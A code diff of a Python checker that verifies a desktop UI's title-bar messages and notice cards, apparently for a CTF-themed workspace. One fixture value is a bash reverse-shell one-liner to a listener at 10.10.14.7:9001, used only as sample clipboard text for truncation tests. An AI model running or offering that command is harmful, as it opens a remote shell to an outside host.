@@ -48,6 +48,7 @@ PARTS = ("middle", "lines", "sharp", "whole", "still")
 SAID = {"target-says-volume": ["volume-1", "VOLUME", " 65%"], "target-says-copied": ["clipboard-copy", "copied · RHOST", "2001:db8:1234:5678:9abc:def0:1234:5678"],
         "launcher-says-copied": ["clipboard-copy", "copied · SCREENSHOT", "~/ctf/inkblot/shots/20261226-151300.png"],
         "launcher-says-long": ["clipboard-copy", "copied · COMMAND FOR THE LISTENER", "bash -i >& /dev/tcp/10.10.14.7/9001 0>&1"],
+        "launcher-says-notice": ["bell", "nmap", "Scan finished: 3 open ports on 10.10.11.42"], "target-says-notice": ["bell", "nmap", "Scan finished"],
         "looks-says-volume": ["volume-x", "MUTED", "100%"], "keys-says-theme": ["sun", "theme", "LIGHT"], "power-says-mic": ["mic-off", "microphone", "MUTED"]}
 faults, counts = [], collections.Counter()
 
@@ -363,15 +364,15 @@ def whole(where, inside, clips, under, may=()):
 
 def says(where, words):
     """A message in a panel's title bar, in place of what stands there, clear of the label. A long value gives up its
-    middle, down to the fifteen letters of an address, and only then the label its end."""
+    middle, and what a notice says its end, down to the fifteen letters of an address, and only then the label its own."""
     label, sign, *_ = words
     told, (*first, value) = [t.get("icon", t["text"]) for t in words[1:]], SAID[where.split("panel-")[1]]
-    head, _, tail = told[-1].partition("…")
-    if told[:-1] != first or not (told[-1] == value or tail and value.startswith(head) and value.endswith(tail)):
+    head, cut, tail = told[-1].partition("…")
+    if told[:-1] != first or not (told[-1] == value or cut and (tail == "") == (first[0] == "bell") and value.startswith(head) and value.endswith(tail)):
         fail("whole", where, "its title bar says %s" % " ".join(told))
     if sign["x"] - label["end"] < GUTTER - 0.6:
         fail("whole", where, "%.0f px between the label and the message" % (sign["x"] - label["end"]))
-    if tail and len(told[-1]) < 15 or label.get("cut") and len(told[-1]) > 15:
+    if cut and len(told[-1]) < 15 or label.get("cut") and len(told[-1]) > 15:
         fail("whole", where, "%d letters of the value, and the label is %s" % (len(told[-1]), "cut" if label.get("cut") else "whole"))
     counts["said"] += 1
     return {label["i"]}
@@ -601,27 +602,29 @@ def strip(where, bar, there, full):
             fail("lines", where, "the box begins at %g and not at %g, the middle or as near as its neighbours let it" % (box["x"], want))
 
 
-def talk(steps, ended):
+def talk(steps, last):
     """Things are said while panels open and close and notices come in. A message has a card, or while a panel is open a
-    place in that one's title bar, never both; a panel that opens or closes ends it. The notices there step aside for a
-    panel until it has closed, and a new one is shown."""
-    before = {"panel": "", "saying": False, "covered": False, "notices": 0, "cards": 0}
+    place in that one's title bar, never both; a panel that opens or closes ends it. No notice is on the screen before
+    the panel there is has closed: what comes meanwhile is told in its title bar."""
+    before, came = {"panel": "", "saying": False, "covered": False, "notices": 0, "cards": 0}, 0
     for step in steps:
         said = step["said"]
         what, now, then = said["what"], said["now"], step["then"]
         where = "state %d, %s" % (step["n"], what + (" " + said["panel"] if what in ("open", "toggle") else ""))
         want = said["panel"] if what == "open" or what == "toggle" and before["panel"] != said["panel"] else "" if what in ("close", "toggle") else before["panel"]
+        came += said["many"]
         muted = what == "theme" and before["panel"] == "looks"
-        word = "VOLUME %s%%" % said["level"] if what == "say" else "theme DARK"
-        cards = 0 if want and want != before["panel"] else min(4, before["cards"] + (what == "notice"))
+        word = {"say": "VOLUME %s%%" % said["level"], "theme": "theme DARK", "notice": "notices 2" if said["many"] == 2 else "nmap Scan %d" % came}.get(what)
+        silent = muted or what == "notice" and not want
         for wrong, why in (
                 (now["panel"] != want, "the panel is %s, not %s" % (now["panel"] or "none", want or "none")),
                 (want != before["panel"] and now["saying"], "the panel changed and a message goes on"),
-                (what in ("say", "theme") and not muted and (not now["saying"] or now["word"] != word), "%s is not said" % word),
-                (muted and now["saying"] and not before["saying"], "looks shows the theme itself, and it is said as well"),
+                (word and not silent and (not now["saying"] or now["word"] != word), "%s is not said" % word),
+                (silent and now["saying"] and now["word"] == word, "%s is on the screen itself, and it is said as well" % word),
                 (before["panel"] and not want and not now["covered"], "the panel is taken for gone while it fades"),
-                (now["cards"] != cards, "%d notices on the screen, not %d" % (now["cards"], cards)),
+                (now["notices"] != min(4, before["notices"] + said["many"]), "%d notices have a card, not %d" % (now["notices"], min(4, before["notices"] + said["many"]))),
                 (then["covered"] != bool(then["panel"]), "a panel is %s, and the screen counts as %s" % (then["panel"] or "closed", "covered" if then["covered"] else "free")),
+                (now["covered"] and now["cards"] or not now["covered"] and now["cards"] != now["notices"], "%d notices of %d on the screen, which is %s" % (now["cards"], now["notices"], "covered" if now["covered"] else "free")),
                 (not then["panel"] and then["cards"] != then["notices"], "%d notices of %d are back" % (then["cards"], then["notices"]))):
             if wrong:
                 fail("whole", where, why)
@@ -630,15 +633,17 @@ def talk(steps, ended):
                 fail("whole", where, "a message with %s has %s and %s in a title bar" % (state["panel"] or "no panel", "a card" if state["card"] else "no card", "a place" if state["bar"] else "none"))
         counts["talks"] += 1
         before = then
-    if not ended:
+    if not last["ended"]:
         fail("whole", "live", "a message does not end")
+    if last["unseen"]:
+        fail("whole", "live", "%d notices are let go that were never on the screen" % len(last["unseen"]))
 
 
 def live(out):
     """The bar and the desk's card, as they come from one state to the next."""
     with open(os.path.join(out, "live.json"), encoding="utf-8") as f:
         *steps, last = json.load(f)
-    talk(steps, last.get("ended"))
+    talk(steps, last)
     boxes = collections.defaultdict(list)
     for step in steps:
         ip, name, level, user, rooted = step["box"]
